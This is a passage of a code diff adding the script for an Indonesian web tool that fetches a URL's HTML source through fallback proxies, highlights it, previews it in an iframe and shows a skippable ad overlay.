+  toastTimer = setTimeout(() => toast.classList.remove('show'), 2400);
+}
+
+function show(el){
+  el.classList.remove('hidden');
+  el.classList.remove('pop');
+  void el.offsetWidth;
+  el.classList.add('pop');
+}
+function hide(el){ el.classList.add('hidden'); }
+
+function formatSize(b){
+  if (b < 1024) return b + ' B';
+  if (b < 1048576) return (b/1024).toFixed(1) + ' KB';
+  return (b/1048576).toFixed(2) + ' MB';
+}
+
+/* ===== HIGHLIGHTER ===== */
+function highlightTag(tag){
+  const tokens = tag.match(/<\/?|\/?>|"[^"]*"|'[^']*'|=|[a-zA-Z_:@#$][a-zA-Z0-9\-_:.@#$]*|\s+|[^\s]/g) || [];
+  let out = '', expectTagName = true, afterEquals = false;
+  for (const t of tokens){
+    if (/^\s+$/.test(t)) { out += t; continue; }
+    if (t === '<' || t === '</'){ out += `<span class="p">${escapeHtml(t)}</span>`; expectTagName = true; afterEquals = false; continue; }
+    if (t === '>' || t === '/>'){ out += `<span class="p">${escapeHtml(t)}</span>`; continue; }
+    if (t === '='){ out += `<span class="p">=</span>`; afterEquals = true; continue; }
+    if (t.startsWith('"') || t.startsWith("'")){ out += `<span class="tok-str">${escapeHtml(t)}</span>`; afterEquals = false; continue; }
+    if (expectTagName){ out += `<span class="tok-tag">${escapeHtml(t)}</span>`; expectTagName = false; continue; }
+    if (afterEquals){ out += `<span class="tok-str">${escapeHtml(t)}</span>`; afterEquals = false; }
+    else { out += `<span class="tok-attr">${escapeHtml(t)}</span>`; }
+  }
+  return out;
+}
+
+function highlightHTML(code){
+  const re = /<!--[\s\S]*?-->|<!\[CDATA\[[\s\S]*?\]\]>|<![^>]*>|<\/?[a-zA-Z][^>]*>/g;
+  let out = '', last = 0, m;
+  while ((m = re.exec(code)) !== null){
+    out += escapeHtml(code.slice(last, m.index));
+    const chunk = m[0];
+    if (chunk.startsWith('<!--')) out += `<span class="tok-comment">${escapeHtml(chunk)}</span>`;
+    else if (chunk.startsWith('<!')) out += `<span class="tok-doctype">${escapeHtml(chunk)}</span>`;
+    else out += highlightTag(chunk);
+    last = re.lastIndex;
+  }
+  out += escapeHtml(code.slice(last));
+  return out;
+}
+
+/* ===== RENDER CODE ===== */
+function renderCode(code, url){
+  currentCode = code;
+  currentUrl  = url;
+  previewLoaded = false;
+
+  console.log(`[CODE VIEW] Render code: ${code.length} karakter`);
+
+  const lines = code.split('\n');
+  gutter.textContent = lines.map((_, i) => i + 1).join('\n');
+
+  let htmlOutput = '';
+  try {
+    htmlOutput = highlightHTML(code);
+    if (!htmlOutput || htmlOutput.length < 1) throw new Error('Highlight kosong');
+  } catch (err) {
+    console.warn('[CODE VIEW] Highlight gagal, pakai plain text:', err);
+    htmlOutput = `<span style="color:#dcdcdc">${escapeHtml(code)}</span>`;
+  }
+  codeEl.innerHTML = htmlOutput;
+
+  const bytes = new Blob([code]).size;
+  $('#fileMeta').textContent = `${lines.length} baris · ${formatSize(bytes)}`;
+
+  let name = 'index.html';
+  try {
+    const u = new URL(url);
+    const seg = u.pathname.split('/').filter(Boolean).pop();
+    if (seg) name = /\.(html?|php|asp|aspx|jsp)$/i.test(seg) ? seg : seg + '.html';
+    else name = u.hostname.replace(/^www\./,'') + '.html';
+  } catch(e){}
+  currentName = name;
+  $('#fileName').textContent = name;
+
+  const oldScan = codeBox.querySelector('.scan');
+  if (oldScan) oldScan.remove();
+  const scan = document.createElement('div');
+  scan.className = 'scan';
+  codeBox.appendChild(scan);
+  setTimeout(() => scan.remove(), 1000);
+
+  codeBox.scrollTop = 0;
+  codeBox.scrollLeft = 0;
+}
+
+/* ===== PREVIEW ===== */
+function loadPreview(){
+  if (previewLoaded) return;
+  let html = currentCode;
+  try {
+    const baseTag = `<base href="${currentUrl}">`;
+    if (/<head[^>]*>/i.test(html)) html = html.replace(/<head[^>]*>/i, m => m + baseTag);
+    else if (/<html[^>]*>/i.test(html)) html = html.replace(/<html[^>]*>/i, m => m + `<head>${baseTag}</head>`);
+    else html = baseTag + html;
+  } catch(e){}
+  previewFrame.srcdoc = html;
+  previewLoaded = true;
+}
+
+function setTab(tab){
+  if (tab === 'code'){
+    codeBox.classList.remove('hidden');
+    previewBox.classList.add('hidden');
+    previewNote.classList.add('hidden');
+    btnTabCode.classList.add('active');
+    btnTabPreview.classList.remove('active');
+  } else {
+    codeBox.classList.add('hidden');
+    previewBox.classList.remove('hidden');
+    previewNote.classList.remove('hidden');
+    btnTabPreview.classList.add('active');
+    btnTabCode.classList.remove('active');
+    loadPreview();
+  }
+}
+btnTabCode.addEventListener('click', () => setTab('code'));
+btnTabPreview.addEventListener('click', () => setTab('preview'));
+
+/* ===== PROGRESS BAR (CEPAT) ===== */
+function startProgress(){
+  let p = 0;
+  barFill.style.width = '0%';
+  clearInterval(progressTimer);
+  // Naik cepat: interval 100ms, lonjakan besar
+  progressTimer = setInterval(() => {
+    p = Math.min(p + 15 + Math.random() * 20, 92);
+    barFill.style.width = p + '%';
+  }, 100);
+}
+function finishProgress(){
+  clearInterval(progressTimer);
+  barFill.style.width = '100%';
+}
+
+/* ===== ADVERTISEMENT SYSTEM ===== */
+const adOverlay = document.getElementById('adOverlay');
+const adSkip = document.getElementById('adSkip');
+
+let adCountdown = 5;
+let adInterval = null;
+
+function showAdvertisement() {
+  adOverlay.classList.remove('hidden');
+  adSkip.disabled = true;
+  adCountdown = 5;
+
+  adSkip.textContent = `SKIP IKLAN (${adCountdown})`;
+
+  adInterval = setInterval(() => {
+    adCountdown--;
+
+    if (adCountdown <= 0) {
+      clearInterval(adInterval);
+      adSkip.disabled = false;
+      adSkip.textContent = 'SKIP IKLAN →';
+    } else {
+      adSkip.textContent = `SKIP IKLAN (${adCountdown})`;
+    }
+  }, 1000);
+}
+
+function closeAdvertisement() {
+  if (adSkip.disabled) return;
+
+  clearInterval(adInterval);
+  adOverlay.classList.add('hidden');
+}
+
+adSkip.addEventListener('click', closeAdvertisement);
+
+window.addEventListener('load', () => {
+  setTimeout(showAdvertisement, 600);
+});
+
+/* ===== FETCH + FALLBACK (CEPAT) ===== */
+async function fetchWithFallback(url){
+  for (let i = 0; i < PROXIES.length; i++){
+    const p = PROXIES[i];
+    loaderText.textContent = `MENGAMBIL VIA ${p.name.toUpperCase()}...`;
+    try {
+      const controller = new AbortController();
+      // Timeout lebih pendek supaya fallback cepat
+      const timeout = setTimeout(() => controller.abort(), 10000);
+      const res = await fetch(p.build(url), { signal: controller.signal });
+      clearTimeout(timeout);
+      if (!res.ok) throw new Error('HTTP ' + res.status);
+      let text = await res.text();
+      text = p.parse(text);
+      if (!text || text.length < 5) throw new Error('Konten kosong');
+      console.log(`[CODE VIEW] Berhasil via ${p.name}, ${text.length} karakter`);
+      return text;
+    } catch (err){
+      console.warn(`[CODE VIEW] proxy ${p.name} gagal:`, err.message);
+    }
+  }
+  throw new Error('Semua proxy gagal. Coba link lain.');
+}
+
+/* ===== HANDLER UTAMA ===== */
+async function handleFetch(){
+  let raw = urlInput.value.trim();
+  if (!raw){
+    urlInput.classList.add('shake');
+    setTimeout(() => urlInput.classList.remove('shake'), 450);
+    urlInput.focus();
+    return;
+  }
+  if (!/^https?:\/\//i.test(raw)) raw = 'https://' + raw;
+
+  hide(result);
+  result.classList.remove('success-flash');
+  show(loader);
+  loader.classList.remove('error');
+  loaderText.textContent = 'MENGHUBUNGKAN KE SERVER...';
+  btnFetch.disabled = true;
+  startProgress();
+
+  try {
+    const html = await fetchWithFallback(raw);
+
+    // Langsung selesai — tidak ada jeda "MERAPIKAN CODE"
+    finishProgress();
+
+    // Render code
+    renderCode(html, raw);
+    setTab('code');
+
+    // Sembunyikan loader & tampilkan hasil segera
+    hide(loader);
+    show(result);
+
+    // Flash hijau singkat
+    setTimeout(() => {
+      result.classList.add('success-flash');
+      setTimeout(() => result.classList.remove('success-flash'), 1000);
+    }, 250);
+
+    // Toast
+    const lines = html.split('\n').length;
+    const size = formatSize(new Blob([html]).size);
+    showToast(`✓ KODE DITEMUKAN · ${lines} baris · ${size}`, 'success');
+
+    setTimeout(() => {
+      result.scrollIntoView({ behavior:'smooth', block:'start' });
+    }, 100);
+
+  } catch (err){
+    console.error('[CODE VIEW] Fetch gagal:', err);
+    clearInterval(progressTimer);
+    barFill.style.width = '100%';
+    loader.classList.add('error');
+    loaderText.textContent = 'GAGAL — ' + err.message.toUpperCase();
+    showToast('✗ ' + err.message, 'error');
+
+    setTimeout(() => {
+      hide(loader);
+      loader.classList.remove('error');
+      barFill.style.width = '0%';
+    }, 2200);
+
+  } finally {
+    btnFetch.disabled = false;
+  }
+}
+
+/* ===== COPY ===== */
+$('#btnCopy').addEventListener('click', async (e) => {
+  const btn = e.currentTarget;
+  const original = btn.textContent;
+  try {
+    await navigator.clipboard.writeText(currentCode);
+    btn.textContent = 'TERCOPY!';
+    btn.style.background = 'var(--green)';
+    showToast('✓ Code disalin ke clipboard', 'success');
+  } catch {
+    btn.textContent = 'GAGAL :(';
+    btn.style.background = 'var(--red)';
+    showToast('✗ Gagal menyalin', 'error');
+  }
+  setTimeout(() => { btn.textContent = original; btn.style.background = ''; }, 1500);
+});
+
+/* ===== DOWNLOAD ===== */
+$('#btnDownload').addEventListener('click', () => {
+  const blob = new Blob([currentCode], { type:'text/html;charset=utf-8' });
+  const a = document.createElement('a');
+  a.href = URL.createObjectURL(blob);
+  a.download = currentName;
+  document.body.appendChild(a);
+  a.click();
+  document.body.removeChild(a);
+  setTimeout(() => URL.revokeObjectURL(a.href), 1000);
+  showToast(`✓ Mengunduh ${currentName}`, 'success');
+});
+
+/* ===== CLOSE ===== */
+$('#btnClose').addEventListener('click', () => {
+  result.style.transition = 'opacity .25s ease, transform .25s ease';
+  result.style.opacity = '0';
+  result.style.transform = 'scale(.95) translateY(16px)';
+  setTimeout(() => {
+    hide(result);
+    result.style.opacity = '';
+    result.style.transform = '';
+    result.style.transition = '';
+    previewFrame.srcdoc = '';
+    previewLoaded = false;
+  }, 250);
+});
+
+/* ===== INIT ===== */
+btnFetch.addEventListener('click', handleFetch);
+urlInput.addEventListener('keydown', (e) => { if (e.key === 'Enter') handleFetch(); });
+window.addEventListener('load', () => { setTimeout(() => urlInput.focus({ preventScroll:true }), 900); });
 </script>
-<noscript><i>Javascript required</i></noscript>
-
 </body>
-</html>
-
+  </html>
